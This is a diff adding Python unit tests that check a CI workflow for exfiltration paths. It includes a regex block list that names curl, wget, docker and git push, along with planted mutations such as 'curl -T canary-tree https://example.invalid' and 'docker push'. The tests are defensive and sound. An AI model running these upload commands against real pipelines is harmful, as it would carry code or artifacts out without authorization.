@@ -63,6 +63,52 @@ class Setup(unittest.TestCase):
         doc["jobs"]["canary"]["steps"] = rest + install
         self.assertTrue(setup_problems(doc))
 
+ALLOWED_USES = ("actions/checkout@", "actions/setup-python@", "actions/setup-go@")
+PUBLISHES = re.compile(r"docker|upload|release|\bgh\b|curl|wget|git\s+push|ghcr|registry|cache", re.IGNORECASE)
+
+
+def publish_problems(doc: dict) -> list[str]:
+    """Everything that could carry a patched tree or binary out of the job (Codex on noema#1949): an action other than checkout and the two setups, a step that uploads, caches, pushes or releases, a secret, a write permission, a trigger that is not a pull request or a push to main."""
+    found = []
+    if doc.get("permissions") != {"contents": "read"}:
+        found.append("permissions are not exactly contents: read")
+    triggers = doc.get(True) or doc.get("on") or {}
+    if set(triggers) != {"pull_request", "push"} or triggers.get("push") != {"branches": ["main"]}:
+        found.append("the triggers are not a pull request and a push to main")
+    if "secrets." in yaml.safe_dump(doc):
+        found.append("the workflow names a secret")
+    for i, s in enumerate(steps(doc)):
+        if "uses" in s and not str(s["uses"]).startswith(ALLOWED_USES):
+            found.append(f"step {i} uses an action that is not checkout or a setup")
+        if PUBLISHES.search(str(s.get("run", ""))):
+            found.append(f"step {i} runs something that can publish or upload")
+    return found
+
+
+class NothingPatchedLeavesTheJob(unittest.TestCase):  # Codex on noema#1949, A2323: the check can fail; the real workflow passes and each plant below is refused
+    def planted(self, mutate: object) -> dict:
+        doc = copy.deepcopy(DOC)
+        mutate(doc)  # type: ignore[operator]
+        return doc
+
+    def test_the_real_workflow_publishes_nothing(self) -> None:
+        self.assertEqual(publish_problems(DOC), [])
+
+    def test_each_way_out_is_refused(self) -> None:
+        for name, mutate in {
+            "upload step": lambda d: steps(d).append({"uses": "actions/upload-artifact@x", "with": {"path": "canary-tree"}}),
+            "cache save": lambda d: steps(d).append({"uses": "actions/cache/save@x", "with": {"path": "canary-tree", "key": "k"}}),
+            "docker push": lambda d: steps(d).append({"run": "docker push ghcr.io/x/y"}),
+            "gh release": lambda d: steps(d).append({"run": "gh release create v0 canary-tree"}),
+            "curl out": lambda d: steps(d).append({"run": "curl -T canary-tree https://example.invalid"}),
+            "write permission": lambda d: d.update(permissions={"contents": "write"}),
+            "a secret": lambda d: steps(d)[-1].update(env={"T": "${{ secrets.X }}"}),
+            "dispatch trigger": lambda d: d[True].update(workflow_dispatch=None),
+        }.items():
+            with self.subTest(name=name):
+                self.assertNotEqual(publish_problems(self.planted(mutate)), [])
+
+
 
 if __name__ == "__main__":
     unittest.main()
